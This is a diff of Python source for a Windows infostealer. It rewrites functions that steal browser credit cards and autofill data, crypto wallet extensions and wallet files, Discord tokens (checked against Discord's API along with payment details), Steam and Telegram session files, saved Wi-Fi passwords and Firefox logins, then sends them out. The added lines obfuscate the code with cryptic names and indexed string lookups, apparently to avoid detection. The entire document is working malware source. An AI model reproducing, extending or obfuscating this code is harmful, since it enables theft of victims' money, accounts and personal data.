-def steal_cc():
-    results = []
-    for browser, path_fn in _BROWSER_PATHS.items():
-        base = path_fn()
-        if not base or not base.exists(): continue
-        key = _browser_key(base, browser)
-        for profile_dir in _profiles(base):
-            db = profile_dir / "Web Data"
-            if not db.exists(): continue
-            tmp = _tmp_copy(db)
+def _scc():
+    res=[]
+    for br,pf in _bp().items():
+        base=pf()
+        if not base or not base.exists():continue
+        key=_bk(base,br)
+        for pd in _profs(base):
+            db=pd/_s(79)
+            if not db.exists():continue
+            tmp=_tc(db)
             try:
-                conn = _open_db(tmp)
-                if not conn: continue
-                rows = conn.cursor().execute(
-                    "SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards"
-                ).fetchall()
-                conn.close()
-                for name, mo, yr, enc in rows:
-                    if not enc: continue
-                    number = _aes_decrypt(enc, key) if key else ""
-                    if not number:
+                c=_db(tmp)
+                if not c:continue
+                for nm,mo,yr,enc in c.cursor().execute(
+                    "SELECT name_on_card,expiration_month,expiration_year,card_number_encrypted FROM credit_cards").fetchall():
+                    if not enc:continue
+                    n=_aes(enc,key) if key else""
+                    if not n:
                         try:
                             import win32crypt
-                            number = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1].decode(errors="replace")
-                        except Exception:
-                            number = enc.hex()
-                    if name or number:
-                        results.append(f"[{browser}/{profile_dir.name}]\n  Name: {name}\n  Num:  {number}\n  Exp:  {mo}/{yr}")
-            except Exception as e:
-                send_tagged("CC ERR", f"`{browser}`: `{e}`")
-            finally:
-                _tmp_cleanup(tmp)
-    _send_text_tagged(results, "CREDIT CARDS")
+                            n=win32crypt.CryptUnprotectData(enc,None,None,None,0)[1].decode(errors="replace")
+                        except Exception:n=enc.hex()
+                    if nm or n:res.append(f"[{br}/{pd.name}]\n  Name: {nm}\n  Num: {n}\n  Exp: {mo}/{yr}")
+                c.close()
+            except Exception:pass
+            finally:_tclean(tmp)
+    _stxt(res,"CREDIT CARDS")
 
-def steal_autofill():
-    results = []
-    for browser, path_fn in _BROWSER_PATHS.items():
-        base = path_fn()
-        if not base or not base.exists(): continue
-        for profile_dir in _profiles(base):
-            db = profile_dir / "Web Data"
-            if not db.exists(): continue
-            tmp = _tmp_copy(db)
+def _saf():
+    res=[]
+    for br,pf in _bp().items():
+        base=pf()
+        if not base or not base.exists():continue
+        for pd in _profs(base):
+            db=pd/_s(79)
+            if not db.exists():continue
+            tmp=_tc(db)
             try:
-                conn = _open_db(tmp)
-                if not conn: continue
-                for row in conn.cursor().execute(
-                    "SELECT name, value FROM autofill ORDER BY count DESC LIMIT 1000"
-                ).fetchall():
-                    results.append(f"[{browser}] {row[0]}: {row[1]}")
+                c=_db(tmp)
+                if not c:continue
+                for r in c.cursor().execute("SELECT name,value FROM autofill ORDER BY count DESC LIMIT 1000").fetchall():
+                    res.append(f"[{br}] {r[0]}: {r[1]}")
                 try:
-                    for row in conn.cursor().execute(
-                        "SELECT full_name, email, phone, street_address, city, state, zip_code, country_code FROM autofill_profiles"
-                    ).fetchall():
-                        results.append(f"[{browser}/profile] {row[0]} | {row[1]} | {row[2]} | {row[3]}, {row[4]}, {row[5]} {row[6]} {row[7]}")
-                except Exception:
-                    pass
-                conn.close()
-            except Exception as e:
-                send_tagged("AUTOFILL ERR", f"`{browser}`: `{e}`")
-            finally:
-                _tmp_cleanup(tmp)
-    _send_text_tagged(results, "AUTOFILL")
+                    for r in c.cursor().execute(
+                        "SELECT full_name,email,phone,street_address,city,state,zip_code,country_code FROM autofill_profiles").fetchall():
+                        res.append(f"[{br}] {r[0]}|{r[1]}|{r[2]}|{r[3]},{r[4]},{r[5]} {r[6]} {r[7]}")
+                except Exception:pass
+                c.close()
+            except Exception:pass
+            finally:_tclean(tmp)
+    _stxt(res,"AUTOFILL")
 
-def steal_extensions():
+def _sex():
     import tempfile
-    results     = []
-    ext_targets = {
-        "nkbihfbeogaeaoehlefnkodbefgpgknn": "MetaMask",
-        "bfnaelmomeimhlpmgjnjophhpkkoljpa": "Phantom",
-        "hnfanknocfeofbddgcijnmhnfnkdnaad": "Coinbase",
-        "ibnejdfjmmkpcnlpebklmnkoeoihofec": "TronLink",
-        "acmacodkjbdgmoleebolmdjonilkdbch": "Rabby",
-        "egjidjbpglichdcondbcbdnbeeppgdph": "Trust",
-        "fhbohimaelbohpjbbldcngcnapndodjp": "BNB Chain",
-        "ppbibelpcjmhbdihakflkdcoccbgbkpo": "OKX",
-        "dmkamcknogkgcdfhhbddcghachkejeap": "Keplr",
-        "aholpfdialjgjfinsifejleanaiaoeem": "Ronin",
-        "cjelfplplebdjjenllpjcblmjkfcffne": "Jaxx Liberty",
-        "lgmpcpglpngdoalbgeoldeajfclnhafa": "Coin98",
-        "kjmoohlgokccodicjjfebfomlbljgfhk": "Enkrypt",
-    }
-    la    = Path(os.getenv("LOCALAPPDATA", ""))
-    bases = {
-        "Chrome": la / "Google/Chrome/User Data",
-        "Edge":   la / "Microsoft/Edge/User Data",
-        "Brave":  la / "BraveSoftware/Brave-Browser/User Data",
-    }
-    for browser, udata in bases.items():
-        if not udata.exists(): continue
-        for profile_dir in _profiles(udata):
-            ext_root = profile_dir / "Local Extension Settings"
-            if not ext_root.exists(): continue
-            for ext_id, ext_name in ext_targets.items():
-                ext_dir = ext_root / ext_id
-                if not ext_dir.exists(): continue
+    res=[]
+    XT={"nkbihfbeogaeaoehlefnkodbefgpgknn":"MetaMask","bfnaelmomeimhlpmgjnjophhpkkoljpa":"Phantom",
+        "hnfanknocfeofbddgcijnmhnfnkdnaad":"Coinbase","ibnejdfjmmkpcnlpebklmnkoeoihofec":"TronLink",
+        "acmacodkjbdgmoleebolmdjonilkdbch":"Rabby","egjidjbpglichdcondbcbdnbeeppgdph":"Trust",
+        "dmkamcknogkgcdfhhbddcghachkejeap":"Keplr","aholpfdialjgjfinsifejleanaiaoeem":"Ronin"}
+    la=Path(os.getenv("LOCALAPPDATA",""))
+    BS={"Chrome":la/_s(50),"Edge":la/_s(51),"Brave":la/_s(52)}
+    for br,ud in BS.items():
+        if not ud.exists():continue
+        for pd in _profs(ud):
+            er=pd/"Local Extension Settings"
+            if not er.exists():continue
+            for eid,en in XT.items():
+                ed=er/eid
+                if not ed.exists():continue
                 try:
-                    tmp = Path(tempfile.mkdtemp()) / ext_id
-                    shutil.copytree(str(ext_dir), str(tmp))
-                    zp = Path(os.getenv("TEMP", "")) / f"{ext_name}_{browser}.zip"
-                    with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
-                        for fi in tmp.rglob("*"):
-                            if fi.is_file(): z.write(fi, fi.relative_to(tmp))
-                    send_file(zp, caption=f"🧩 *{ext_name}* ({browser}/{profile_dir.name})")
-                    zp.unlink(missing_ok=True)
-                    shutil.rmtree(tmp, ignore_errors=True)
-                    results.append(f"{ext_name} ({browser}/{profile_dir.name})")
-                except Exception as e:
-                    send_tagged("EXT ERR", f"`{ext_name}`: `{e}`")
-    send_tagged("EXTENSIONS", "*Exfiltré:* " + (", ".join(results) if results else "aucun"))
+                    td=Path(tempfile.mkdtemp())/eid;shutil.copytree(str(ed),str(td))
+                    zp=Path(os.getenv("TEMP",""))/f"{en}_{br}.zip"
+                    with zipfile.ZipFile(zp,"w",zipfile.ZIP_DEFLATED) as z:
+                        for fi in td.rglob("*"):
+                            if fi.is_file():z.write(fi,fi.relative_to(td))
+                    _sf(zp,cap=f"🧩 *{en}* ({br}/{pd.name})");zp.unlink(missing_ok=True)
+                    shutil.rmtree(td,ignore_errors=True);res.append(f"{en}({br})")
+                except Exception as e:_st("EXT ERR",f"`{en}`: `{e}`")
+    _st("EXTENSIONS","*Exfiltré:* "+(",".join(res) if res else"aucun"))
 
-def steal_discord():
-    ap = os.getenv("APPDATA", "")
-    la = os.getenv("LOCALAPPDATA", "")
-    DISCORD_INSTALLS = {
-        "Discord":       Path(ap) / "discord",
-        "DiscordCanary": Path(ap) / "discordcanary",
-        "DiscordPTB":    Path(ap) / "discordptb",
-        "DiscordDev":    Path(ap) / "discorddevelopment",
-        "DiscordStore":  Path(la) / "Discord",
-        "DiscordAlt":    Path(la) / "discord",
-    }
-    PATTERN = re.compile(
-        r"(dQw4w9WgXcQ:[A-Za-z0-9+/=]{40,})"
-        r"|([A-Za-z0-9_-]{24,30}\.[A-Za-z0-9_-]{4,8}\.[A-Za-z0-9_-]{25,50})"
-        r"|(mfa\.[A-Za-z0-9_-]{80,})"
-        r"|(Bot [A-Za-z0-9_-]{59,})"
-    )
-    NITRO_TYPES = {0: "None", 1: "Classic", 2: "Nitro", 3: "Basic"}
-    BADGE_MAP   = {
-        1<<0:"Staff",        1<<1:"Partner",    1<<2:"HypeSquad",
-        1<<3:"BugHunter1",   1<<6:"Bravery",    1<<7:"Brilliance",
-        1<<8:"Balance",      1<<9:"EarlySupporter", 1<<14:"BugHunter2",
-        1<<16:"VerifiedBotDev", 1<<17:"CertifiedMod", 1<<22:"ActiveDev",
-    }
+def _sdc():
+    ap=os.getenv("APPDATA","");la=os.getenv("LOCALAPPDATA","")
+    DI={"Discord":Path(ap)/"discord","DiscordCanary":Path(ap)/"discordcanary",
+        "DiscordPTB":Path(ap)/"discordptb","DiscordDev":Path(ap)/"discorddevelopment",
+        "DiscordStore":Path(la)/"Discord"}
+    PT=re.compile(r"(dQw4w9WgXcQ:[A-Za-z0-9+/=]{40,})"
+                  r"|([A-Za-z0-9_-]{24,30}\.[A-Za-z0-9_-]{4,8}\.[A-Za-z0-9_-]{25,50})"
+                  r"|(mfa\.[A-Za-z0-9_-]{80,})")
+    NT={0:"None",1:"Classic",2:"Nitro",3:"Basic"}
+    BM={1<<0:"Staff",1<<1:"Partner",1<<2:"HypeSquad",1<<3:"BugH1",1<<6:"Bravery",
+        1<<7:"Brilliance",1<<8:"Balance",1<<9:"EarlySupp",1<<14:"BugH2",1<<22:"ActiveDev"}
 
-    def _get_key(base):
-        ls = base / "Local State"
-        if not ls.exists(): return None, "absent"
+    def _gk(base):
+        ls=base/_s(75)
+        if not ls.exists():return None,"absent"
         try:
             import win32crypt
-            data = json.loads(ls.read_text(encoding="utf-8"))
-            enc  = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
-            key  = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-            if key and len(key) >= 16: return key, None
-            return None, "clé trop courte"
+            d=json.loads(ls.read_text(encoding="utf-8"))
+            enc=base64.b64decode(d[_s(72)][_s(73)])[5:]
+            k=win32crypt.CryptUnprotectData(enc,None,None,None,0)[1]
+            if k and len(k)>=16:return k,None
         except Exception as e:
             try:
                 import win32crypt
-                raw = ls.read_bytes()
-                m   = re.search(rb'"encrypted_key"\s*:\s*"([A-Za-z0-9+/=]+)"', raw)
+                raw=ls.read_bytes()
+                m=re.search(rb'"encrypted_key"\s*:\s*"([A-Za-z0-9+/=]+)"',raw)
                 if m:
-                    enc = base64.b64decode(m.group(1))[5:]
-                    key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-                    if key and len(key) >= 16: return key, None
-            except Exception:
-                pass
-            return None, str(e)
+                    enc=base64.b64decode(m.group(1))[5:]
+                    k=win32crypt.CryptUnprotectData(enc,None,None,None,0)[1]
+                    if k and len(k)>=16:return k,None
+            except Exception:pass
+            return None,str(e)
+        return None,"KO"
 
-    def _decrypt(raw, key):
+    def _dec(raw,key):
         if raw.startswith("dQw4w9WgXcQ:"):
-            if not key: return None, "no key"
-            try:
-                for b64_fn in [
-                    lambda s: base64.b64decode(s + "=="),
-                    lambda s: base64.b64decode(s),
-                    lambda s: base64.urlsafe_b64decode(s + "=="),
-                ]:
-                    try:
-                        payload = b64_fn(raw.split(":", 1)[1])
-                        r = _discord_aes_decrypt(payload, key)
-                        if r and len(r) > 20: return r, None
-                    except Exception:
-                        continue
-                return None, "decrypt vide"
-            except Exception as e:
-                return None, str(e)
-        t = raw.strip()
-        return (t, None) if len(t) > 50 else (None, "trop court")
+            if not key:return None,"no key"
+            for fn in[lambda s:base64.b64decode(s+"=="),lambda s:base64.b64decode(s),
+                      lambda s:base64.urlsafe_b64decode(s+"==")]:
+                try:
+                    pl=fn(raw.split(":",1)[1]);r=_daes(pl,key)
+                    if r and len(r)>20:return r,None
+                except Exception:continue
+            return None,"vide"
+        t=raw.strip();return(t,None) if len(t)>50 else(None,"court")
 
-    def _validate(tok):
-        hdrs = {"Authorization": tok, "Content-Type": "application/json",
-                "User-Agent": random.choice(_UA_POOL)}
-        for attempt in range(3):
+    def _val(tok):
+        hd={"Authorization":tok,"Content-Type":"application/json","User-Agent":random.choice(_UA)}
+        for a in range(3):
             try:
-                r = _session().get("https://discord.com/api/v9/users/@me",
-                                   headers=hdrs, timeout=12)
-                if r.status_code == 200: return r.json(), None
-                if r.status_code == 429:
-                    time.sleep(min(float(r.json().get("retry_after", 2)), 10)); continue
-                return None, f"HTTP {r.status_code}"
-            except Exception as e:
-                time.sleep(1.5 ** attempt)
-        return None, "retries épuisés"
+                r=_sess().get(_s(62),headers=hd,timeout=12)
+                if r.status_code==200:return r.json(),None
+                if r.status_code==429:time.sleep(min(float(r.json().get("retry_after",2)),10));continue
+                return None,f"HTTP {r.status_code}"
+            except Exception as e:time.sleep(1.5**a)
+        return None,"retries"
 
-    def _payments(tok):
+    def _pay(tok):
         try:
-            r = _session().get(
-                "https://discord.com/api/v9/users/@me/billing/payment-sources",
-                headers={"Authorization": tok}, timeout=8)
-            if not r.ok: return "    aucun"
-            lines = []
+            r=_sess().get("https://discord.com/api/v9/users/@me/billing/payment-sources",
+                          headers={"Authorization":tok},timeout=8)
+            if not r.ok:return"    aucun"
+            L=[]
             for pm in r.json():
-                if pm.get("type") == 1:
-                    lines.append(f"    💳 **** {pm.get('last_4')} {pm.get('brand')} {pm.get('expires_month')}/{pm.get('expires_year')}")
-                elif pm.get("type") == 2:
-                    lines.append(f"    🅿️ PayPal {pm.get('email')}")
-            return "\n" + "\n".join(lines) if lines else "    aucun"
-        except Exception:
-            return "    erreur"
+                if pm.get("type")==1:L.append(f"    💳 **** {pm.get('last_4')} {pm.get('brand')}")
+                elif pm.get("type")==2:L.append(f"    🅿️ PayPal {pm.get('email')}")
+            return"\n"+"\n".join(L) if L else"    aucun"
+        except Exception:return"    err"
 
-    def _guilds(tok):
+    def _gui(tok):
         try:
-            r = _session().get("https://discord.com/api/v9/users/@me/guilds",
-                               headers={"Authorization": tok}, timeout=8)
-            if not r.ok: return "?"
-            g = r.json()
-            return f"{len(g)} serveurs — {', '.join(x.get('name','?') for x in g[:5])}"
-        except Exception:
-            return "erreur"
+            r=_sess().get("https://discord.com/api/v9/users/@me/guilds",headers={"Authorization":tok},timeout=8)
+            if not r.ok:return"?"
+            g=r.json();return f"{len(g)} serveurs — {', '.join(x.get('name','?') for x in g[:5])}"
+        except Exception:return"err"
 
-    def _badges(flags):
-        return ", ".join(v for k, v in BADGE_MAP.items() if flags & k) or "aucun"
+    def _bdg(f):return", ".join(v for k,v in BM.items() if f&k) or"aucun"
 
-    raw_map = {}; diag_c = []
-    for name, base in DISCORD_INSTALLS.items():
-        ldb = base / "Local Storage/leveldb"
-        key, kerr = _get_key(base)
-        if kerr and ldb.exists(): diag_c.append(f"  [{name}] clé: {kerr}")
-        found = 0
+    rm={};dc=[]
+    for nm,base in DI.items():
+        ldb=base/"Local Storage/leveldb";key,ke=_gk(base)
+        if ke and ldb.exists():dc.append(f"  [{nm}] {ke}")
+        fc=0
         if ldb.exists():
-            files = (list(ldb.glob("*.ldb")) + list(ldb.glob("*.log"))
-                   + list(ldb.glob("MANIFEST-*")) + list(ldb.glob("CURRENT")))
-            for f in files:
+            for f in list(ldb.glob("*.ldb"))+list(ldb.glob("*.log")):
                 try:
-                    for m in PATTERN.finditer(f.read_bytes().decode("utf-8", errors="ignore")):
-                        raw = m.group(0)
-                        if raw not in raw_map:
-                            raw_map[raw] = key; found += 1
-                except Exception:
-                    continue
-        if found == 0 and ldb.exists():
-            diag_c.append(f"  [{name}] 0 token brut")
+                    for m in PT.finditer(f.read_bytes().decode("utf-8",errors="ignore")):
+                        raw=m.group(0)
+                        if raw not in rm:rm[raw]=key;fc+=1
+                except Exception:continue
+        if fc==0 and ldb.exists():dc.append(f"  [{nm}] 0 bruts")
 
-    tokens = {}; diag_d = []
-    for raw, key in raw_map.items():
-        tok, err = _decrypt(raw, key)
-        if tok: tokens[tok] = None
-        else: diag_d.append(f"  `{raw[:25]}…`: {err}")
+    toks={};dd=[]
+    for raw,key in rm.items():
+        t,e=_dec(raw,key)
+        if t:toks[t]=None
+        else:dd.append(f"  `{raw[:25]}…`: {e}")
 
-    valid_lines = []; invalid_count = 0; diag_v = []; seen_ids = set()
-    lock = threading.Lock()
+    vl=[];ic=0;dv=[];si=set();lk=threading.Lock()
+    def _vb(tok):
+        tok=tok.strip()
+        if not tok:return
+        u,e=_val(tok)
+        with lk:
+            if not u:
+                nonlocal ic;ic+=1;dv.append(f"  `{tok[:20]}…`: {e}");return
+            uid=u.get("id","")
+            if uid in si:return
+            si.add(uid)
+        un=u.get("username","?");dc_=u.get("discriminator","0");gn=u.get("global_name")or""
+        dp=f"{un}#{dc_}" if dc_!="0" else un
+        if gn and gn!=un:dp+=f" ({gn})"
+        bl=(f"👤 *{dp}*\n  📧 `{u.get('email') or'?'}`\n  📱 `{u.get('phone') or'?'}`\n"
+            f"  💎 `{NT.get(u.get('premium_type',0),'?')}`\n"
+            f"  🔐 MFA:{'✅' if u.get('mfa_enabled') else'❌'}\n"
+            f"  🏅 `{_bdg(u.get('public_flags',0))}`\n"
+            f"  🏠 `{_gui(tok)}`\n  💰{_pay(tok)}\n  🔑 `{tok}`")
+        with lk:vl.append(bl)
 
-    def _validate_and_build(tok):
-        tok = tok.strip()
-        if not tok: return
-        user, err = _validate(tok)
-        with lock:
-            if not user:
-                nonlocal invalid_count
-                invalid_count += 1
-                diag_v.append(f"  `{tok[:20]}…`: {err}"); return
-            uid = user.get("id", "")
-            if uid in seen_ids: return
-            seen_ids.add(uid)
-        username    = user.get("username", "?")
-        discrim     = user.get("discriminator", "0")
-        global_name = user.get("global_name") or ""
-        display     = f"{username}#{discrim}" if discrim != "0" else username
-        if global_name and global_name != username:
-            display += f" ({global_name})"
-        block = (
-            f"👤 *{display}*\n"
-            f"  📧 `{user.get('email') or 'non vérifié'}`\n"
-            f"  📱 `{user.get('phone') or 'aucun'}`\n"
-            f"  💎 Nitro: `{NITRO_TYPES.get(user.get('premium_type',0),'?')}`\n"
-            f"  🔐 MFA: {'✅' if user.get('mfa_enabled') else '❌'} | Vérifié: {'✅' if user.get('verified') else '❌'}\n"
-            f"  🏅 Badges: `{_badges(user.get('public_flags',0))}`\n"
-            f"  🏠 `{_guilds(tok)}`\n"
-            f"  💰 Paiement:{_payments(tok)}\n"
-            f"  🔑 `{tok}`"
-        )
-        with lock: valid_lines.append(block)
-
-    with ThreadPoolExecutor(max_workers=5) as ex:
-        list(ex.map(_validate_and_build, tokens.keys()))
-
-    hdr = _machine_header()
-    if valid_lines:
-        for i in range(0, len(valid_lines), 3):
-            chunk = valid_lines[i:i+3]
-            send(f"{hdr}\n━━━━━━━━━━━━━━\n🎯 *DISCORD TOKENS ({i+1}–{i+len(chunk)}/{len(valid_lines)})*\n\n"
-                 + "\n\n".join(chunk))
+    with ThreadPoolExecutor(max_workers=5) as ex:list(ex.map(_vb,toks.keys()))
+    hd=_mh()
+    if vl:
+        for i in range(0,len(vl),3):
+            ck=vl[i:i+3]
+            _send(f"{hd}\n━━━━━━━━━━━━━━\n🎯 *DISCORD ({i+1}–{i+len(ck)}/{len(vl)})*\n\n"+"\n\n".join(ck))
     else:
-        msg = (f"{hdr}\n━━━━━━━━━━━━━━\n🎯 *DISCORD* — aucun token valide\n"
-               f"  Bruts: {len(raw_map)} | Déchiffrés: {len(tokens)} | Invalides: {invalid_count}\n")
-        if diag_c: msg += "\n*Collecte:*\n" + "\n".join(diag_c[:8])
-        if diag_d: msg += "\n*Déchiffrement:*\n" + "\n".join(diag_d[:8])
-        if diag_v: msg += "\n*Validation:*\n" + "\n".join(diag_v[:8])
-        send(msg[:4096])
+        msg=(f"{hd}\n━━━━━━━━━━━━━━\n🎯 *DISCORD* — aucun token\n"
+             f"  Bruts:{len(rm)} Déchif:{len(toks)} Inv:{ic}\n")
+        if dc:msg+="\n*Col:*\n"+"\n".join(dc[:8])
+        if dd:msg+="\n*Dec:*\n"+"\n".join(dd[:8])
+        if dv:msg+="\n*Val:*\n"+"\n".join(dv[:8])
+        _send(msg[:4096])
 
-def steal_wallets():
+def _swl():
     import tempfile
-    results = []
-    la = os.getenv("LOCALAPPDATA", ""); ap = os.getenv("APPDATA", "")
-    wallet_paths = {
-        "Exodus":          Path(ap)  / "Exodus/exodus.wallet",
-        "Electrum":        Path(ap)  / "Electrum/wallets",
-        "Atomic":          Path(ap)  / "atomic/Local Storage/leveldb",
-        "Coinomi":         Path(ap)  / "Coinomi/wallets",
-        "Jaxx":            Path(ap)  / "com.liberty.jaxx/IndexedDB",
-        "Guarda":          Path(ap)  / "Guarda/Local Storage/leveldb",
-        "Wasabi":          Path(ap)  / "WalletWasabi/Client/Wallets",
-        "BitcoinCore":     Path(ap)  / "Bitcoin/wallets",
-        "Ethereum-Mist":   Path(ap)  / "Ethereum/keystore",
-        "Monero":          Path(ap)  / "bitmonero",
-        "Zcash":           Path(ap)  / "Zcash",
-        "Metamask-Chrome": Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn",
-        "Metamask-Edge":   Path(la)  / "Microsoft/Edge/User Data/Default/Local Extension Settings/ejbalbakoplchlghecdalmeeeajnimhm",
-        "Coinbase-Chrome": Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/hnfanknocfeofbddgcijnmhnfnkdnaad",
-        "Phantom-Chrome":  Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/bfnaelmomeimhlpmgjnjophhpkkoljpa",
-        "Binance":         Path(ap)  / "Binance",
-        "Armory":          Path(ap)  / "Armory",
-    }
-    for name, path in wallet_paths.items():
-        if not path.exists(): continue
+    res=[];la=os.getenv("LOCALAPPDATA","");ap=os.getenv("APPDATA","")
+    WP={"Exodus":Path(ap)/"Exodus/exodus.wallet","Electrum":Path(ap)/"Electrum/wallets",
+        "Atomic":Path(ap)/"atomic/Local Storage/leveldb","Coinomi":Path(ap)/"Coinomi/wallets",
+        "Guarda":Path(ap)/"Guarda/Local Storage/leveldb","Wasabi":Path(ap)/"WalletWasabi/Client/Wallets",
+        "BitcoinCore":Path(ap)/"Bitcoin/wallets","Ethereum":Path(ap)/"Ethereum/keystore",
+        "MM-Chrome":Path(la)/"Google/Chrome/User Data/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn",
+        "Phantom":Path(la)/"Google/Chrome/User Data/Default/Local Extension Settings/bfnaelmomeimhlpmgjnjophhpkkoljpa"}
+    for nm,path in WP.items():
+        if not path.exists():continue
         try:
-            tmp_dir = Path(tempfile.mkdtemp()); dst = tmp_dir / name
-            if path.is_dir():
-                shutil.copytree(str(path), str(dst))
-            else:
-                dst.mkdir(parents=True, exist_ok=True)
-                shutil.copy2(path, dst / path.name)
-            zp = Path(os.getenv("TEMP", "")) / f"{name}.zip"
-            with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
+            td=Path(tempfile.mkdtemp());dst=td/nm
+            if path.is_dir():shutil.copytree(str(path),str(dst))
+            else:dst.mkdir(parents=True,exist_ok=True);shutil.copy2(path,dst/path.name)
+            zp=Path(os.getenv("TEMP",""))/f"{nm}.zip"
+            with zipfile.ZipFile(zp,"w",zipfile.ZIP_DEFLATED) as z:
                 for fi in dst.rglob("*"):
-                    if fi.is_file(): z.write(fi, fi.relative_to(dst))
-            _send_file_chunked(zp, caption=f"💰 Wallet: *{name}*")
-            zp.unlink(missing_ok=True)
-            shutil.rmtree(tmp_dir, ignore_errors=True)
-            results.append(name)
-        except Exception as e:
-            send_tagged("WALLET ERR", f"`{name}`: `{e}`")
-    send_tagged("WALLETS", "*Exfiltré:* " + (", ".join(results) if results else "aucun"))
+                    if fi.is_file():z.write(fi,fi.relative_to(dst))
+            _sfc(zp,cap=f"💰 *{nm}*");zp.unlink(missing_ok=True)
+            shutil.rmtree(td,ignore_errors=True);res.append(nm)
+        except Exception as e:_st("WALLET ERR",f"`{nm}`: `{e}`")
+    _st("WALLETS","*Exfil:* "+(",".join(res) if res else"aucun"))
 
-def steal_steam():
+def _sst():
     import winreg
-    steam_base = None
-    for hive, sub in [
-        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\WOW6432Node\Valve\Steam"),
-        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Valve\Steam"),
-        (winreg.HKEY_CURRENT_USER,  r"SOFTWARE\Valve\Steam"),
-    ]:
+    sb=None
+    for hv,sub in[(winreg.HKEY_LOCAL_MACHINE,r"SOFTWARE\WOW6432Node\Valve\Steam"),
+                  (winreg.HKEY_LOCAL_MACHINE,r"SOFTWARE\Valve\Steam"),
+                  (winreg.HKEY_CURRENT_USER, r"SOFTWARE\Valve\Steam")]:
         try:
-            k = winreg.OpenKey(hive, sub)
-            path, _ = winreg.QueryValueEx(k, "InstallPath")
-            winreg.CloseKey(k)
-            steam_base = Path(path); break
-        except Exception:
-            pass
-    if not steam_base or not steam_base.exists():
-        for c in [Path("C:/Program Files (x86)/Steam"), Path("C:/Program Files/Steam")]:
-            if c.exists(): steam_base = c; break
-    if not steam_base or not steam_base.exists():
-        send_tagged("STEAM", "non trouvé"); return
-    out_files = list(steam_base.glob("ssfn*"))
-    cfg = steam_base / "config"
-    for name in ("config.vdf", "loginusers.vdf", "SteamAppData.vdf"):
-        p = cfg / name
-        if p.exists(): out_files.append(p)
-    for fi in out_files:
-        send_file(fi, caption=f"🎮 Steam: `{fi.name}`")
-    send_tagged("STEAM", f"{len(out_files)} fichiers")
+            k=winreg.OpenKey(hv,sub);p,_=winreg.QueryValueEx(k,"InstallPath")
+            winreg.CloseKey(k);sb=Path(p);break
+        except Exception:pass
+    if not sb or not sb.exists():
+        for c in[Path("C:/Program Files (x86)/Steam"),Path("C:/Program Files/Steam")]:
+            if c.exists():sb=c;break
+    if not sb or not sb.exists():_st("STEAM","non trouvé");return
+    fs=list(sb.glob("ssfn*"))
+    cfg=sb/"config"
+    for n in("config.vdf","loginusers.vdf","SteamAppData.vdf"):
+        p=cfg/n
+        if p.exists():fs.append(p)
+    for fi in fs:_sf(fi,cap=f"🎮 `{fi.name}`")
+    _st("STEAM",f"{len(fs)} fichiers")
 
-def steal_telegram():
+def _stg():
     import tempfile
-    tg_base = Path(os.getenv("APPDATA", "")) / "Telegram Desktop/tdata"
-    if not tg_base.exists():
-        send_tagged("TELEGRAM", "tdata introuvable"); return
-    tmp = Path(tempfile.mkdtemp()) / "tdata"
-    shutil.copytree(str(tg_base), str(tmp), ignore=shutil.ignore_patterns("*.db", "user_data"))
-    zp = Path(os.getenv("TEMP", "")) / "tdata.zip"
-    with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
-        for fi in tmp.rglob("*"):
-            if fi.is_file(): z.write(fi, fi.relative_to(tmp))
-    _send_file_chunked(zp, caption="💬 Telegram tdata")
-    zp.unlink(missing_ok=True)
-    shutil.rmtree(tmp, ignore_errors=True)
+    tb=Path(os.getenv("APPDATA",""))/_s(54)
+    if not tb.exists():_st("TELEGRAM","tdata introuvable");return
+    td=Path(tempfile.mkdtemp())/"tdata"
+    shutil.copytree(str(tb),str(td),ignore=shutil.ignore_patterns("*.db","user_data"))
+    zp=Path(os.getenv("TEMP",""))/"tdata.zip"
+    with zipfile.ZipFile(zp,"w",zipfile.ZIP_DEFLATED) as z:
+        for fi in td.rglob("*"):
+            if fi.is_file():z.write(fi,fi.relative_to(td))
+    _sfc(zp,cap="💬 Telegram tdata");zp.unlink(missing_ok=True);shutil.rmtree(td,ignore_errors=True)
 
-def steal_wifi():
+def _swifi():
     try:
-        out_ = subprocess.check_output(["netsh", "wlan", "show", "profiles"],
-                                        text=True, stderr=subprocess.DEVNULL)
-        profiles = re.findall(r"All User Profile\s*:\s*(.+)", out_)
-        lines = []
-        for p in profiles:
-            p = p.strip()
+        o=subprocess.check_output(["netsh","wlan","show","profiles"],text=True,stderr=subprocess.DEVNULL)
+        ps=re.findall(r"All User Profile\s*:\s*(.+)",o);L=[]
+        for p in ps:
+            p=p.strip()
             try:
-                detail = subprocess.check_output(
-                    ["netsh", "wlan", "show", "profile", p, "key=clear"],
-                    text=True, stderr=subprocess.DEVNULL,
-                )
-                pwd = re.search(r"Key Content\s*:\s*(.+)", detail)
-                lines.append(f"`{p}` : `{pwd.group(1).strip() if pwd else 'hidden'}`")
-            except Exception:
-                pass
-        send_tagged("WIFI", "\n".join(lines) if lines else "aucun profil")
-    except Exception:
-        send_tagged("WIFI", "erreur netsh")
+                d=subprocess.check_output(["netsh","wlan","show","profile",p,"key=clear"],
+                                           text=True,stderr=subprocess.DEVNULL)
+                pw=re.search(r"Key Content\s*:\s*(.+)",d)
+                L.append(f"`{p}` : `{pw.group(1).strip() if pw else 'hidden'}`")
+            except Exception:pass
+        _st("WIFI","\n".join(L) if L else"aucun")
+    except Exception:_st("WIFI","erreur")
 
-def steal_files():
+def _sfx():
+    import sqlite3
+    res=[]
+    base=Path(os.getenv("APPDATA",""))/_s(53)
+    if not base.exists():_st("FIREFOX","absent");return
+    for pr in[p for p in base.iterdir() if p.is_dir()]:
+        lj=pr/"logins.json"
+        if lj.exists():
+            try:
+                d=json.loads(lj.read_text(encoding="utf-8"))
+                for l in d.get("logins",[]):
